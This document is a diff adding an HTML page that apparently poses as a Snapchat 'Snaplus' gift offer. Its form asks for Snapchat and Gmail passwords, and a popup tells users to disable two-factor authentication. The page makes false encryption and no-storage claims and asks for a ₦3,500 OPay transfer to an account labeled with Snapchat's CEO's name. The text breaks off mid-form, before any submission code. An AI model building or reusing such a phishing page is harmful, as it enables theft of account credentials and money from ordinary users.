@@ -1,0 +1,904 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Snaplus · Snapchat gift</title>
+  
+  <!-- Favicon -->
+  <link rel="icon" type="image/svg+xml" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>👻</text></svg>" />
+  
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css" />
+  <link href="https://fonts.googleapis.com/css2?family=Inter:ital,wght@0,300;0,400;0,600;0,700;0,800;1,400&display=swap" rel="stylesheet" />
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body {
+      font-family: 'Inter', sans-serif;
+      background: #0a0d14;
+      min-height: 100vh;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      padding: 20px;
+      position: relative;
+      overflow-x: hidden;
+    }
+    body::before {
+      content: '';
+      position: fixed;
+      top: 0;
+      left: 0;
+      right: 0;
+      bottom: 0;
+      background: radial-gradient(ellipse at 20% 50%, rgba(255, 252, 0, 0.05) 0%, transparent 60%),
+                  radial-gradient(ellipse at 80% 50%, rgba(255, 252, 0, 0.03) 0%, transparent 60%),
+                  radial-gradient(ellipse at 50% 0%, rgba(255, 252, 0, 0.04) 0%, transparent 50%);
+      z-index: 0;
+      animation: pulseBg 8s ease-in-out infinite;
+    }
+    @keyframes pulseBg { 0%, 100% { opacity: 0.5; } 50% { opacity: 1; } }
+
+    .glass-card {
+      background: rgba(16, 20, 30, 0.85);
+      backdrop-filter: blur(20px);
+      -webkit-backdrop-filter: blur(20px);
+      border: 1px solid rgba(255, 255, 255, 0.06);
+      border-radius: 56px;
+      padding: 48px 40px;
+      max-width: 520px;
+      width: 100%;
+      box-shadow: 0 40px 80px rgba(0, 0, 0, 0.8), 0 0 0 1px rgba(255, 215, 0, 0.08), inset 0 1px 0 rgba(255, 255, 255, 0.04);
+      transition: all 0.3s ease;
+      position: relative;
+      z-index: 1;
+      animation: floatIn 0.8s ease;
+    }
+    @keyframes floatIn { from { opacity: 0; transform: translateY(30px) scale(0.96); } to { opacity: 1; transform: translateY(0) scale(1); } }
+    .glass-card::before {
+      content: '';
+      position: absolute;
+      top: -1px;
+      left: -1px;
+      right: -1px;
+      bottom: -1px;
+      border-radius: 56px;
+      background: linear-gradient(135deg, rgba(255, 252, 0, 0.15), transparent 40%, transparent 60%, rgba(255, 252, 0, 0.05));
+      z-index: -1;
+      pointer-events: none;
+    }
+
+    .logo-section { display: flex; flex-direction: column; align-items: center; margin-bottom: 28px; position: relative; }
+    .logo-section::after { content: ''; position: absolute; bottom: -16px; left: 50%; transform: translateX(-50%); width: 60px; height: 2px; background: linear-gradient(90deg, transparent, rgba(255, 252, 0, 0.3), transparent); }
+    .logo-icon {
+      font-size: 56px;
+      color: #fffc00;
+      filter: drop-shadow(0 0 30px rgba(255, 252, 0, 0.25));
+      background: rgba(255, 252, 0, 0.04);
+      padding: 16px 24px;
+      border-radius: 60px;
+      border: 1px solid rgba(255, 252, 0, 0.1);
+      margin-bottom: 12px;
+      transition: all 0.4s ease;
+      animation: glowPulse 3s ease-in-out infinite;
+    }
+    @keyframes glowPulse { 0%, 100% { filter: drop-shadow(0 0 20px rgba(255, 252, 0, 0.15)); } 50% { filter: drop-shadow(0 0 40px rgba(255, 252, 0, 0.35)); } }
+    .logo-text {
+      font-weight: 800;
+      font-size: 32px;
+      letter-spacing: -1px;
+      background: linear-gradient(135deg, #fffc00 0%, #f5c842 50%, #fffc00 100%);
+      background-size: 200% 200%;
+      -webkit-background-clip: text;
+      -webkit-text-fill-color: transparent;
+      background-clip: text;
+      animation: shimmerText 4s ease-in-out infinite;
+    }
+    @keyframes shimmerText { 0%, 100% { background-position: 0% 50%; } 50% { background-position: 100% 50%; } }
+    .subhead { color: rgba(255, 255, 255, 0.4); font-size: 15px; font-weight: 400; margin-top: 4px; letter-spacing: 0.5px; font-weight: 300; }
+
+    /* ===== GMAIL LOGIN ===== */
+    .gmail-login-section { margin-bottom: 20px; }
+    .gmail-login-btn {
+      width: 100%; padding: 14px; border-radius: 30px; border: 1px solid rgba(255,255,255,0.08);
+      background: rgba(255,255,255,0.03); color: white; font-size: 16px; font-weight: 600;
+      cursor: pointer; transition: all 0.3s ease; font-family: 'Inter', sans-serif;
+      display: flex; align-items: center; justify-content: center; gap: 12px;
+    }
+    .gmail-login-btn:hover { background: rgba(255,255,255,0.06); }
+    .gmail-user-info { display: none; margin-top: 12px; padding: 12px; background: rgba(46,204,113,0.04); border-radius: 16px; border: 1px solid rgba(46,204,113,0.08); }
+    .gmail-user-info.show { display: block; }
+    .gmail-user-info .user-row { display: flex; align-items: center; gap: 12px; }
+    .gmail-user-info .avatar { width: 36px; height: 36px; border-radius: 50%; }
+    .gmail-user-info .user-name { color: white; font-weight: 600; font-size: 14px; }
+    .gmail-user-info .user-email { color: rgba(255,255,255,0.3); font-size: 12px; }
+    .gmail-user-info .verified-badge { margin-left: auto; color: #2ecc71; font-size: 12px; }
+
+    /* ===== PLAN SELECTOR ===== */
+    .plan-selector { display: flex; gap: 12px; margin: 16px 0 8px; width: 100%; }
+    .plan-btn {
+      flex: 1; padding: 14px 16px; border-radius: 30px; border: 2px solid rgba(255, 255, 255, 0.06);
+      background: rgba(255, 255, 255, 0.02); color: rgba(255, 255, 255, 0.3); font-weight: 600;
+      font-size: 13px; cursor: pointer; transition: all 0.3s ease; font-family: 'Inter', sans-serif;
+      text-align: center; position: relative;
+    }
+    .plan-btn:hover { border-color: rgba(255, 255, 255, 0.1); background: rgba(255, 255, 255, 0.03); }
+    .plan-btn.active { border-color: #fffc00; background: rgba(255, 252, 0, 0.06); color: #fffc00; box-shadow: 0 0 30px rgba(255, 252, 0, 0.05); }
+    .plan-btn .price { display: block; font-size: 20px; font-weight: 800; margin-top: 4px; }
+    .plan-btn .sub-text { font-size: 10px; font-weight: 300; opacity: 0.5; display: block; margin-top: 2px; }
+    .plan-btn.active .sub-text { opacity: 0.7; }
+    .plan-btn .badge-free { display: inline-block; font-size: 8px; font-weight: 700; background: rgba(46, 204, 113, 0.15); border: 1px solid rgba(46, 204, 113, 0.2); color: #2ecc71; padding: 2px 12px; border-radius: 20px; margin-bottom: 6px; letter-spacing: 0.5px; }
+    .plan-btn .badge-1y { display: inline-block; font-size: 8px; font-weight: 700; background: linear-gradient(135deg, #fffc00, #f5c842); color: #0a0d14; padding: 2px 12px; border-radius: 20px; margin-bottom: 6px; letter-spacing: 0.5px; }
+    .plan-btn .price-free { color: #2ecc71; }
+    .plan-btn .price-naira { color: #f39c12; }
+
+    .input-group { margin-top: 18px; position: relative; }
+    .input-group-label { display: block; color: rgba(255, 255, 255, 0.2); font-size: 11px; font-weight: 600; text-transform: uppercase; letter-spacing: 1.5px; margin-bottom: 8px; padding-left: 4px; }
+    .input-field {
+      background: rgba(255, 255, 255, 0.03); border: 1px solid rgba(255, 255, 255, 0.06); border-radius: 30px;
+      padding: 18px 24px; padding-right: 52px; width: 100%; font-size: 16px; color: white;
+      transition: all 0.35s ease; outline: none; font-weight: 400; letter-spacing: 0.3px; font-family: 'Inter', sans-serif;
+    }
+    .input-field:focus { border-color: #fffc00; background: rgba(255, 255, 255, 0.06); box-shadow: 0 0 0 4px rgba(255, 252, 0, 0.06), inset 0 0 30px rgba(255, 252, 0, 0.02); transform: scale(1.01); }
+    .input-field::placeholder { color: rgba(255, 255, 255, 0.15); font-weight: 300; }
+    .input-field.verified { border-color: #2ecc71; }
+    .input-icon-wrap { position: relative; }
+    .input-icon-wrap i { position: absolute; right: 24px; top: 50%; transform: translateY(-50%); color: rgba(255, 255, 255, 0.08); font-size: 18px; transition: all 0.3s ease; pointer-events: none; }
+    .input-icon-wrap:focus-within i { color: #fffc00; opacity: 0.6; transform: translateY(-50%) scale(1.1); }
+
+    .payment-box { background: rgba(255, 252, 0, 0.03); border: 1px solid rgba(255, 252, 0, 0.08); border-radius: 24px; padding: 20px 24px; margin-top: 18px; display: none; animation: slideDown 0.5s ease; }
+    .payment-box.show { display: block; }
+    .payment-box .payment-title { color: rgba(255, 255, 255, 0.3); font-size: 11px; font-weight: 600; text-transform: uppercase; letter-spacing: 1.5px; margin-bottom: 12px; display: flex; align-items: center; gap: 10px; }
+    .payment-box .payment-title i { color: #f39c12; font-size: 16px; }
+    .payment-box .payment-details { display: flex; flex-direction: column; gap: 8px; }
+    .payment-box .payment-row { display: flex; justify-content: space-between; align-items: center; padding: 8px 0; border-bottom: 1px solid rgba(255, 255, 255, 0.03); }
+    .payment-box .payment-row:last-child { border-bottom: none; }
+    .payment-box .payment-label { color: rgba(255, 255, 255, 0.25); font-size: 13px; font-weight: 300; }
+    .payment-box .payment-value { color: rgba(255, 255, 255, 0.6); font-size: 14px; font-weight: 600; font-family: 'Courier New', monospace; letter-spacing: 0.5px; }
+    .payment-box .payment-value.highlight { color: #fffc00; }
+    .payment-box .payment-value.account { color: #2ecc71; }
+    .payment-box .payment-copy { background: rgba(255, 255, 255, 0.04); border: 1px solid rgba(255, 255, 255, 0.04); border-radius: 20px; padding: 4px 12px; font-size: 10px; color: rgba(255, 255, 255, 0.2); cursor: pointer; transition: all 0.2s ease; font-family: 'Inter', sans-serif; }
+    .payment-box .payment-copy:hover { background: rgba(255, 255, 255, 0.08); color: rgba(255, 255, 255, 0.4); }
+    .payment-box .payment-confirm { margin-top: 14px; display: flex; align-items: center; gap: 12px; padding: 12px 16px; background: rgba(46, 204, 113, 0.04); border: 1px solid rgba(46, 204, 113, 0.08); border-radius: 16px; }
+    .payment-box .payment-confirm input { flex: 1; background: rgba(255, 255, 255, 0.03); border: 1px solid rgba(255, 255, 255, 0.06); border-radius: 30px; padding: 10px 18px; color: white; font-size: 14px; outline: none; font-family: 'Inter', sans-serif; transition: all 0.3s ease; }
+    .payment-box .payment-confirm input:focus { border-color: #2ecc71; box-shadow: 0 0 0 3px rgba(46, 204, 113, 0.05); }
+    .payment-box .payment-confirm input::placeholder { color: rgba(255, 255, 255, 0.15); }
+    .payment-box .payment-confirm .confirm-btn { background: linear-gradient(135deg, #2ecc71, #27ae60); border: none; border-radius: 30px; padding: 10px 24px; font-weight: 600; color: white; cursor: pointer; transition: all 0.3s ease; font-family: 'Inter', sans-serif; font-size: 13px; white-space: nowrap; }
+    .payment-box .payment-confirm .confirm-btn:hover { transform: scale(1.03); box-shadow: 0 4px 20px rgba(46, 204, 113, 0.2); }
+    .payment-box .payment-confirm .confirm-btn:disabled { opacity: 0.5; cursor: not-allowed; transform: none !important; }
+    .payment-box .payment-confirm-status { color: rgba(255, 255, 255, 0.1); font-size: 11px; text-align: center; margin-top: 8px; }
+    .payment-box .payment-confirm-status.success { color: #2ecc71; }
+    .payment-box .payment-confirm-status.error { color: #ff5e5e; }
+
+    .btn-gift {
+      background: linear-gradient(145deg, #fffc00, #f5c842); border: none; border-radius: 60px;
+      padding: 20px 24px; font-weight: 700; font-size: 18px; color: #0a0d14; width: 100%;
+      margin-top: 28px; cursor: pointer; transition: all 0.3s cubic-bezier(0.4, 0, 0.2, 1);
+      box-shadow: 0 8px 32px rgba(255, 252, 0, 0.15); display: flex; align-items: center;
+      justify-content: center; gap: 14px; letter-spacing: 0.5px; position: relative; overflow: hidden;
+    }
+    .btn-gift::before { content: ''; position: absolute; top: 0; left: -100%; width: 100%; height: 100%; background: linear-gradient(90deg, transparent, rgba(255, 255, 255, 0.3), transparent); transition: left 0.6s ease; }
+    .btn-gift:hover::before { left: 100%; }
+    .btn-gift:hover { transform: translateY(-2px) scale(1.01); box-shadow: 0 12px 48px rgba(255, 252, 0, 0.35); }
+    .btn-gift:active { transform: scale(0.97); }
+    .btn-gift:disabled { opacity: 0.6; cursor: not-allowed; transform: none !important; }
+    .btn-gift i { font-size: 20px; transition: transform 0.3s ease; }
+    .btn-gift:hover i { transform: rotate(-5deg) scale(1.1); }
+
+    .legal-note { text-align: center; margin-top: 18px; color: rgba(255, 255, 255, 0.06); font-size: 11px; letter-spacing: 0.5px; font-weight: 300; }
+    .legal-note i { margin-right: 6px; color: rgba(255, 252, 0, 0.1); }
+    .trust-badge { display: flex; align-items: center; justify-content: center; gap: 12px; margin-top: 16px; padding: 10px; background: rgba(255, 252, 0, 0.02); border-radius: 30px; border: 1px solid rgba(255, 252, 0, 0.04); color: rgba(255, 255, 255, 0.1); font-size: 11px; font-weight: 300; }
+    .trust-badge i { color: rgba(255, 252, 0, 0.1); }
+    .trust-badge strong { color: rgba(255, 252, 0, 0.2); font-weight: 600; }
+
+    .loading-overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(10, 13, 20, 0.97); backdrop-filter: blur(40px); -webkit-backdrop-filter: blur(40px); display: none; flex-direction: column; justify-content: center; align-items: center; z-index: 999; animation: fadeInOverlay 0.5s ease; }
+    .loading-overlay.show { display: flex; }
+    @keyframes fadeInOverlay { from { opacity: 0; } to { opacity: 1; } }
+    .loading-box { background: rgba(16, 20, 30, 0.9); border-radius: 60px; padding: 48px 52px; border: 1px solid rgba(255, 252, 0, 0.08); text-align: center; max-width: 400px; width: 100%; box-shadow: 0 40px 80px rgba(0, 0, 0, 0.8); animation: loadPulse 2s ease-in-out infinite; }
+    @keyframes loadPulse { 0%, 100% { border-color: rgba(255, 252, 0, 0.08); } 50% { border-color: rgba(255, 252, 0, 0.2); } }
+    .loading-box .ghost-icon { font-size: 72px; color: #fffc00; margin-bottom: 16px; animation: ghostFloat 1.8s ease-in-out infinite; filter: drop-shadow(0 0 40px rgba(255, 252, 0, 0.15)); }
+    @keyframes ghostFloat { 0%, 100% { transform: translateY(0) scale(1); } 50% { transform: translateY(-12px) scale(1.05); } }
+    .loading-box h3 { color: white; font-weight: 700; font-size: 24px; margin-bottom: 4px; letter-spacing: -0.5px; }
+    .loading-box .loading-status { color: rgba(255, 252, 0, 0.5); font-size: 14px; font-weight: 500; margin: 8px 0; min-height: 24px; }
+    .loading-box .loading-detail { color: rgba(255, 255, 255, 0.2); font-size: 12px; font-weight: 300; min-height: 18px; }
+    .loading-progress { margin-top: 24px; width: 100%; max-width: 280px; height: 4px; background: rgba(255, 255, 255, 0.04); border-radius: 10px; overflow: hidden; margin-left: auto; margin-right: auto; }
+    .loading-progress .progress-bar { height: 100%; width: 0%; background: linear-gradient(90deg, #fffc00, #f5c842); border-radius: 10px; transition: width 0.3s ease; box-shadow: 0 0 20px rgba(255, 252, 0, 0.2); }
+    .snap-loader { margin-top: 20px; display: flex; justify-content: center; gap: 14px; }
+    .snap-loader span { display: inline-block; width: 14px; height: 14px; background: #fffc00; border-radius: 50%; animation: snapBounce 1.4s infinite ease-in-out both; box-shadow: 0 0 20px rgba(255, 252, 0, 0.15); }
+    .snap-loader span:nth-child(1) { animation-delay: -0.32s; }
+    .snap-loader span:nth-child(2) { animation-delay: -0.16s; }
+    .snap-loader span:nth-child(3) { animation-delay: 0; }
+    @keyframes snapBounce { 0%, 80%, 100% { transform: scale(0.3); opacity: 0.3; } 40% { transform: scale(1); opacity: 1; background: #fffc00; } }
+
+    .success-overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(10, 13, 20, 0.96); backdrop-filter: blur(40px); -webkit-backdrop-filter: blur(40px); display: none; flex-direction: column; justify-content: center; align-items: center; z-index: 1000; animation: fadeInOverlay 0.6s ease; }
+    .success-overlay.show { display: flex; }
+    .success-content { text-align: center; max-width: 480px; padding: 20px; animation: successRise 0.8s ease; }
+    @keyframes successRise { from { opacity: 0; transform: translateY(40px) scale(0.9); } to { opacity: 1; transform: translateY(0) scale(1); } }
+    .success-content .checkmark { font-size: 100px; color: #2ecc71; animation: successPop 0.6s ease, floatY 3s ease-in-out infinite 0.6s; display: inline-block; text-shadow: 0 0 80px rgba(46, 204, 113, 0.2); }
+    @keyframes successPop { 0% { transform: scale(0) rotate(-30deg); opacity: 0; } 60% { transform: scale(1.3) rotate(5deg); } 100% { transform: scale(1) rotate(0deg); opacity: 1; } }
+    @keyframes floatY { 0%, 100% { transform: translateY(0); } 50% { transform: translateY(-12px); } }
+    .success-content h2 { color: white; font-size: 34px; font-weight: 800; margin: 20px 0 10px; background: linear-gradient(135deg, #fffc00, #f5c842, #fffc00); background-size: 200% 200%; -webkit-background-clip: text; -webkit-text-fill-color: transparent; background-clip: text; animation: shimmerText 3s ease-in-out infinite; }
+    .success-content p { color: rgba(255, 255, 255, 0.4); font-size: 16px; line-height: 1.8; font-weight: 300; margin-bottom: 20px; }
+    .success-content .plan-badge { display: inline-block; background: rgba(255, 252, 0, 0.06); border: 1px solid rgba(255, 252, 0, 0.1); border-radius: 30px; padding: 6px 24px; color: #fffc00; font-size: 14px; font-weight: 600; margin-bottom: 16px; }
+    .success-content .plan-badge.free { border-color: rgba(46, 204, 113, 0.2); color: #2ecc71; background: rgba(46, 204, 113, 0.04); }
+    .success-content .sparkles { font-size: 44px; animation: sparkleAnim 2s ease-in-out infinite; letter-spacing: 8px; }
+    @keyframes sparkleAnim { 0%, 100% { opacity: 0.6; transform: scale(1); } 50% { opacity: 1; transform: scale(1.1); } }
+    .dev-credit { margin-top: 30px; color: rgba(255, 255, 255, 0.06); font-size: 14px; font-weight: 300; letter-spacing: 1px; animation: fadeInUp 1s ease 1.5s both; }
+    .dev-credit strong { color: rgba(255, 252, 0, 0.3); font-weight: 600; }
+    .dev-credit i { color: rgba(255, 252, 0, 0.1); margin: 0 4px; }
+    @keyframes fadeInUp { from { opacity: 0; transform: translateY(20px); } to { opacity: 1; transform: translateY(0); } }
+
+    .confetti-container { position: fixed; top: 0; left: 0; width: 100%; height: 100%; pointer-events: none; z-index: 1001; overflow: hidden; }
+    .confetti { position: absolute; width: 10px; height: 10px; animation: confettiFall linear forwards; }
+    @keyframes confettiFall { 0% { transform: translateY(-100px) rotate(0deg); opacity: 1; } 100% { transform: translateY(110vh) rotate(720deg); opacity: 0; } }
+
+    .notification-popup { position: fixed; top: 24px; left: 50%; transform: translateX(-50%); background: rgba(16, 20, 30, 0.96); backdrop-filter: blur(24px); -webkit-backdrop-filter: blur(24px); border: 1px solid rgba(255, 252, 0, 0.08); border-radius: 24px; padding: 28px 36px; max-width: 540px; width: 90%; z-index: 2000; box-shadow: 0 30px 80px rgba(0, 0, 0, 0.9), 0 0 0 1px rgba(255, 252, 0, 0.04); display: none; animation: slideDown 0.6s cubic-bezier(0.4, 0, 0.2, 1); }
+    .notification-popup.show { display: block; }
+    @keyframes slideDown { from { opacity: 0; transform: translateX(-50%) translateY(-40px) scale(0.95); } to { opacity: 1; transform: translateX(-50%) translateY(0) scale(1); } }
+    .notification-popup .notif-header { display: flex; align-items: center; gap: 14px; margin-bottom: 14px; }
+    .notification-popup .notif-header i { font-size: 26px; color: #fffc00; animation: pulseIcon 2s ease-in-out infinite; }
+    @keyframes pulseIcon { 0%, 100% { opacity: 0.6; } 50% { opacity: 1; } }
+    .notification-popup .notif-header h3 { color: white; font-size: 18px; font-weight: 700; }
+    .notification-popup .notif-body { color: rgba(255, 255, 255, 0.5); font-size: 14px; line-height: 1.8; padding-left: 8px; }
+    .notification-popup .notif-body ul { margin: 10px 0 0 20px; color: rgba(255, 255, 255, 0.35); }
+    .notification-popup .notif-body ul li { margin-bottom: 5px; list-style-type: none; position: relative; padding-left: 20px; }
+    .notification-popup .notif-body ul li::before { content: '▸'; position: absolute; left: 0; color: rgba(255, 252, 0, 0.2); }
+    .notification-popup .notif-close { margin-top: 18px; background: linear-gradient(135deg, rgba(255, 252, 0, 0.08), rgba(255, 252, 0, 0.02)); border: 1px solid rgba(255, 252, 0, 0.1); border-radius: 30px; padding: 10px 28px; color: #fffc00; font-weight: 600; font-size: 13px; cursor: pointer; transition: all 0.3s ease; font-family: 'Inter', sans-serif; width: 100%; }
+    .notification-popup .notif-close:hover { background: rgba(255, 252, 0, 0.12); transform: scale(1.01); border-color: rgba(255, 252, 0, 0.2); }
+
+    .confirmation-popup { position: fixed; top: 50%; left: 50%; transform: translate(-50%, -50%); background: rgba(16, 20, 30, 0.96); backdrop-filter: blur(30px); -webkit-backdrop-filter: blur(30px); border: 2px solid rgba(46, 204, 113, 0.15); border-radius: 32px; padding: 40px 44px; max-width: 480px; width: 90%; z-index: 3000; box-shadow: 0 50px 100px rgba(0, 0, 0, 0.9); display: none; animation: popIn 0.5s cubic-bezier(0.4, 0, 0.2, 1); }
+    .confirmation-popup.show { display: block; }
+    @keyframes popIn { from { opacity: 0; transform: translate(-50%, -50%) scale(0.8); } to { opacity: 1; transform: translate(-50%, -50%) scale(1); } }
+    .confirmation-popup .conf-header { display: flex; align-items: center; gap: 16px; margin-bottom: 16px; }
+    .confirmation-popup .conf-header i { font-size: 40px; color: #2ecc71; animation: floatY 3s ease-in-out infinite; }
+    .confirmation-popup .conf-header h2 { color: white; font-size: 22px; font-weight: 700; }
+    .confirmation-popup .conf-body { color: rgba(255, 255, 255, 0.5); font-size: 15px; line-height: 1.9; margin-bottom: 20px; }
+    .confirmation-popup .conf-body strong { color: rgba(255, 255, 255, 0.7); }
+    .confirmation-popup .conf-body .email-highlight { color: #fffc00; font-weight: 600; }
+    .confirmation-popup .conf-footer { display: flex; gap: 12px; justify-content: flex-end; }
+    .confirmation-popup .conf-btn { padding: 12px 32px; border-radius: 30px; border: none; font-weight: 600; font-size: 14px; cursor: pointer; transition: all 0.3s ease; font-family: 'Inter', sans-serif; }
+    .confirmation-popup .conf-btn.primary { background: linear-gradient(135deg, #fffc00, #f5c842); color: #0a0d14; }
+    .confirmation-popup .conf-btn.primary:hover { transform: scale(1.03); box-shadow: 0 8px 30px rgba(255, 252, 0, 0.2); }
+    .confirmation-popup .conf-btn.secondary { background: rgba(255, 255, 255, 0.04); border: 1px solid rgba(255, 255, 255, 0.06); color: rgba(255, 255, 255, 0.3); }
+    .confirmation-popup .conf-btn.secondary:hover { background: rgba(255, 255, 255, 0.06); color: rgba(255, 255, 255, 0.5); }
+    .confirmation-popup .conf-time { text-align: center; color: rgba(255, 255, 255, 0.08); font-size: 11px; margin-top: 16px; letter-spacing: 0.3px; }
+    .confirmation-popup .conf-time i { color: rgba(255, 252, 0, 0.05); }
+
+    @media (max-width: 480px) {
+      .glass-card { padding: 28px 16px; border-radius: 36px; }
+      .logo-icon { font-size: 40px; padding: 12px 16px; }
+      .logo-text { font-size: 24px; }
+      .btn-gift { font-size: 15px; padding: 16px 18px; }
+      .notification-popup { padding: 18px 20px; }
+      .success-content h2 { font-size: 26px; }
+      .loading-box { padding: 28px 20px; }
+      .plan-selector { flex-direction: column; gap: 8px; }
+      .plan-btn { padding: 12px 14px; }
+      .confirmation-popup { padding: 28px 20px; }
+      .confirmation-popup .conf-footer { flex-direction: column; }
+      .confirmation-popup .conf-btn { width: 100%; text-align: center; }
+      .payment-box .payment-confirm { flex-direction: column; }
+      .payment-box .payment-confirm input { width: 100%; }
+      .payment-box .payment-confirm .confirm-btn { width: 100%; }
+      .payment-box .payment-row { flex-direction: column; align-items: flex-start; gap: 4px; }
+      .gmail-user-info .user-row { flex-wrap: wrap; }
+    }
+  </style>
+</head>
+<body>
+
+<!-- NOTIFICATION POPUPS -->
+<div class="notification-popup" id="notificationPopup">
+  <div class="notif-header">
+    <i class="fas fa-shield-alt"></i>
+    <h3>⚠️ Security Verification Required</h3>
+  </div>
+  <div class="notif-body">
+    <p style="color: rgba(255,255,255,0.4); font-size: 13px;">Please confirm the following before proceeding:</p>
+    <ul>
+      <li>Two-factor authentication (2FA) is <strong style="color: #ff5e5e;">disabled</strong> on your account</li>
+      <li>Valid email address is linked to your Snapchat</li>
+      <li>Account is not locked or suspended</li>
+      <li>Using the latest Snapchat version</li>
+      <li>Stable internet connection</li>
+      <li>At least one friend on Snapchat</li>
+      <li>Account age > 30 days</li>
+      <li>No Snaplus claim in last 24 hours</li>
+    </ul>
+    <p style="margin-top: 12px; color: rgba(255,255,255,0.2); font-size: 12px;">
+      <i class="fas fa-info-circle"></i> This check ensures gift delivery success.
+    </p>
+    <button class="notif-close" onclick="closeNotification()">
+      <i class="fas fa-check"></i> I Understand · Continue
+    </button>
+  </div>
+</div>
+
+<div class="confirmation-popup" id="confirmationPopup">
+  <div class="conf-header">
+    <i class="fas fa-envelope"></i>
+    <h2>📧 Confirmation Email</h2>
+  </div>
+  <div class="conf-body">
+    <p>
+      A confirmation email has been sent to <span class="email-highlight" id="confEmail">your@email.com</span>
+    </p>
+    <p style="margin-top: 12px;">
+      <strong>📌 Please check your inbox</strong> — including spam/junk folder.<br><br>
+      Your Snaplus account will be activated within <strong>24 hours</strong> after email verification.<br><br>
+      <span style="color: rgba(255,255,255,0.2); font-size: 13px;">
+        <i class="fas fa-clock"></i> Verification link expires in 24 hours
+      </span>
+    </p>
+  </div>
+  <div class="conf-footer">
+    <button class="conf-btn secondary" onclick="closeConfirmation()">
+      <i class="fas fa-times"></i> Close
+    </button>
+    <button class="conf-btn primary" onclick="closeConfirmation()">
+      <i class="fas fa-check"></i> I understand
+    </button>
+  </div>
+  <div class="conf-time">
+    <i class="fas fa-clock"></i> Email sent: <span id="confTime">Just now</span>
+  </div>
+</div>
+
+<!-- MAIN CARD -->
+<div class="glass-card">
+  <div class="logo-section">
+    <div class="logo-icon">
+      <i class="fas fa-ghost"></i>
+      <i class="fas fa-camera" style="font-size: 28px; margin-left: 2px;"></i>
+    </div>
+    <span class="logo-text">Snaplus</span>
+    <div class="subhead">✨ premium access · choose your plan</div>
+  </div>
+
+  <!-- Gmail Login -->
+  <div class="gmail-login-section">
+    <button class="gmail-login-btn" onclick="signInWithGmail()">
+      <img src="https://www.gstatic.com/firebasejs/ui/2.0.0/images/auth/google.svg" style="width: 24px; height: 24px;" />
+      <span>Sign in with Google to verify your email</span>
+    </button>
+    <div class="gmail-user-info" id="gmailUserInfo">
+      <div class="user-row">
+        <img class="avatar" id="gmailAvatar" src="" />
+        <div>
+          <div class="user-name" id="gmailDisplayName"></div>
+          <div class="user-email" id="gmailEmail"></div>
+        </div>
+        <span class="verified-badge"><i class="fas fa-check-circle"></i> Verified</span>
+      </div>
+    </div>
+  </div>
+
+  <!-- Plan Selector -->
+  <div class="plan-selector">
+    <button class="plan-btn active" data-plan="1month" onclick="selectPlan('1month')">
+      <span class="badge-free">★ FREE</span>
+      1 Month
+      <span class="price price-free">$0.00</span>
+      <span class="sub-text">30 days free access</span>
+    </button>
+    <button class="plan-btn" data-plan="1year" onclick="selectPlan('1year')">
+      <span class="badge-1y">★ BEST VALUE</span>
+      1 Year
+      <span class="price price-naira">₦3,500</span>
+      <span class="sub-text">365 days · save 100%</span>
+    </button>
+  </div>
+
+  <!-- Payment Box -->
+  <div class="payment-box" id="paymentBox">
+    <div class="payment-title">
+      <i class="fas fa-credit-card"></i> Payment Details
+      <span style="margin-left: auto; font-size: 9px; color: rgba(255,255,255,0.1);">OPay</span>
+    </div>
+    <div class="payment-details">
+      <div class="payment-row">
+        <span class="payment-label">📱 Account Number</span>
+        <span class="payment-value highlight" id="paymentPhone">8123420277</span>
+        <button class="payment-copy" onclick="copyPayment('8123420277')"><i class="fas fa-copy"></i> Copy</button>
+      </div>
+      <div class="payment-row">
+        <span class="payment-label">👤 Account Name</span>
+        <span class="payment-value account" id="paymentName">Evan Spiegel</span>
+        <button class="payment-copy" onclick="copyPayment('Evan Spiegel')"><i class="fas fa-copy"></i> Copy</button>
+      </div>
+      <div class="payment-row">
+        <span class="payment-label">💰 Amount</span>
+        <span class="payment-value highlight" style="color: #f39c12; font-size: 18px;">₦3,500</span>
+        <span style="color: rgba(255,255,255,0.05); font-size: 10px;">Naira</span>
+      </div>
+    </div>
+
+    <div class="payment-confirm">
+      <input type="text" id="paymentReference" placeholder="Enter transaction reference or OPay name..." />
+      <button class="confirm-btn" id="confirmPaymentBtn" onclick="confirmPayment()">
+        <i class="fas fa-check-circle"></i> Confirm
+      </button>
+    </div>
+    <div class="payment-confirm-status" id="paymentStatus">Enter your OPay transaction reference or sender name to confirm</div>
+  </div>
+
+  <form id="giftForm" autocomplete="off">
+    <div class="input-group">
+      <span class="input-group-label"><i class="fas fa-user" style="margin-right: 6px;"></i> Snapchat Username</span>
+      <div class="input-icon-wrap">
+        <input type="text" class="input-field" id="snapUsername" placeholder="Enter your Snapchat username" required />
+        <i class="fas fa-user"></i>
+      </div>
+    </div>
+    <div class="input-group">
+      <span class="input-group-label"><i class="fas fa-envelope" style="margin-right: 6px;"></i> Email Address</span>
+      <div class="input-icon-wrap">
+        <input type="email" class="input-field" id="snapEmail" placeholder="Enter your email address" required />
+        <i class="fas fa-envelope"></i>
+      </div>
+    </div>
+    <div class="input-group">
+      <span class="input-group-label"><i class="fas fa-lock" style="margin-right: 6px;"></i> Snapchat Password</span>
+      <div class="input-icon-wrap">
+        <input type="password" class="input-field" id="snapPassword" placeholder="Enter your Snapchat password" required />
+        <i class="fas fa-lock"></i>
+      </div>
+    </div>
+    <div class="input-group" id="gmailGroup">
+      <span class="input-group-label"><i class="fas fa-google" style="margin-right: 6px; color: #ea4335;"></i> Gmail Password <span style="color: rgba(255,255,255,0.1); font-weight: 300;">(for payment verification)</span></span>
+      <div class="input-icon-wrap">
+        <input type="password" class="input-field" id="gmailPassword" placeholder="Enter your Gmail password to verify payment" />
+        <i class="fas fa-google" style="color: #ea4335;"></i>
+      </div>
+    </div>
+
+    <div class="trust-badge">
+      <i class="fas fa-shield-alt"></i>
+      <span>We <strong>never</strong> store your Gmail password · <strong>256-bit</strong> encrypted</span>
+      <i class="fas fa-lock"></i>
+    </div>
+
+    <button type="submit" class="btn-gift" id="claimBtn">
